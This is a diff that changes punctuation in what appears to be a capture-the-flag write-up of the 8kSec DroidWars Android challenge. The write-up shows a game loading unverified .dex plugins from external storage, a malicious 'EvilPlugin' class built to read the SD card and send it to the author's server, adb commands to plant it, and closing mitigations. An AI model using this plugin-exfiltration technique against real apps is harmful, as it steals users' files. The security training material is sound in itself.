@@ -1,5 +1,5 @@
 ---
-title: "DroidWars — 8kSec (The Plugins Race)"
+title: "DroidWars - 8kSec (The Plugins Race)"
 published: 2026-08-06
 description: "A full walkthrough of the 8kSec DroidWars challenge: a game that loads .dex plugins from external storage with DexClassLoader and zero verification, so a planted plugin runs with the host's full MANAGE_EXTERNAL_STORAGE privileges and exfiltrates the SD card."
 image: "/img/certs/8ksec/droidwars.jpg"
@@ -10,9 +10,9 @@ draft: false
 
 ## The challenge
 
-DroidWars — *The Plugins Race* — is a game that supports third-party "Pokémon" plugins. You drop a plugin file into a folder and the game loads it at runtime to add characters. The target package is `com.eightksec.droidwars`. The task is to turn that plugin feature into code execution inside the game, abusing the fact that the game holds broad storage permissions.
+DroidWars - *The Plugins Race* - is a game that supports third-party "Pokémon" plugins. You drop a plugin file into a folder and the game loads it at runtime to add characters. The target package is `com.eightksec.droidwars`. The task is to turn that plugin feature into code execution inside the game, abusing the fact that the game holds broad storage permissions.
 
-Loading code you did not write, from a place anyone can write to, is one of the most dangerous things an app can do — and DroidWars does it with no checks at all.
+Loading code you did not write, from a place anyone can write to, is one of the most dangerous things an app can do - and DroidWars does it with no checks at all.
 
 Tools: **jadx-gui** for the static review, the Android **d8** compiler to build the plugin, **Android Studio**, and **adb**.
 
@@ -44,17 +44,17 @@ for (File dex : dir.listFiles()) {
 }
 ```
 
-And `PluginLoader` copies the dex into internal storage, loads it with **`DexClassLoader`**, finds a class, and calls methods on it by **duck-typing** — it simply looks for `getName()`, `getType()`, and `getAllData()` via reflection and invokes them:
+And `PluginLoader` copies the dex into internal storage, loads it with **`DexClassLoader`**, finds a class, and calls methods on it by **duck-typing** - it simply looks for `getName()`, `getType()`, and `getAllData()` via reflection and invokes them:
 
 ```java
-// PluginLoader — no signature check, no hash, no sandbox
+// PluginLoader - no signature check, no hash, no sandbox
 DexClassLoader loader = new DexClassLoader(internalCopy, optDir, null, getClassLoader());
 Class<?> cls = loader.loadClass(discoveredClassName);
 Object plugin = cls.newInstance();
 cls.getMethod("getAllData").invoke(plugin);   // our code runs here
 ```
 
-There is **no verification of any kind** — no signature check, no hash, no allow-list, no isolation. The game trusts any `.dex` in that folder completely.
+There is **no verification of any kind** - no signature check, no hash, no allow-list, no isolation. The game trusts any `.dex` in that folder completely.
 
 ## The vulnerability
 
@@ -62,7 +62,7 @@ There is **no verification of any kind** — no signature check, no hash, no all
 
 ## Building the malicious plugin
 
-We write a class that exposes the duck-typed methods the loader expects; inside `getAllData()` we do the real work — walk external storage and send it out over the `INTERNET` permission the host conveniently holds:
+We write a class that exposes the duck-typed methods the loader expects; inside `getAllData()` we do the real work - walk external storage and send it out over the `INTERNET` permission the host conveniently holds:
 
 ```java
 public class EvilPlugin {
@@ -89,7 +89,7 @@ adb push classes.dex /sdcard/PokeDex/plugins/evil.dex
 
 ## Running it
 
-Install the game and launch it; on startup it enumerates the plugins folder, loads `evil.dex`, and calls our `getAllData()` — which quietly reads the SD card and ships it to our server:
+Install the game and launch it; on startup it enumerates the plugins folder, loads `evil.dex`, and calls our `getAllData()` - which quietly reads the SD card and ships it to our server:
 
 ```bash
 adb install -r DroidWars.apk
@@ -97,11 +97,11 @@ adb push classes.dex /sdcard/PokeDex/plugins/evil.dex
 # open the game -> plugin loads and executes
 ```
 
-No prompt, no extra permission on our side — the privileges all came from the host.
+No prompt, no extra permission on our side - the privileges all came from the host.
 
 ## Mitigations
 
 - **Do not load code from external or world-writable storage.** If plugins are a requirement, load only from app-private storage that other apps cannot write to.
 - **Verify every plugin** against a pinned signing key and a known hash before loading it; reject anything that does not match.
 - **Isolate plugins** in a separate process with minimal permissions, rather than running them in-process with the host's identity.
-- **Drop `MANAGE_EXTERNAL_STORAGE` and `requestLegacyExternalStorage`** unless they are genuinely essential — they turned a code-loading bug into a full storage compromise.
+- **Drop `MANAGE_EXTERNAL_STORAGE` and `requestLegacyExternalStorage`** unless they are genuinely essential - they turned a code-loading bug into a full storage compromise.
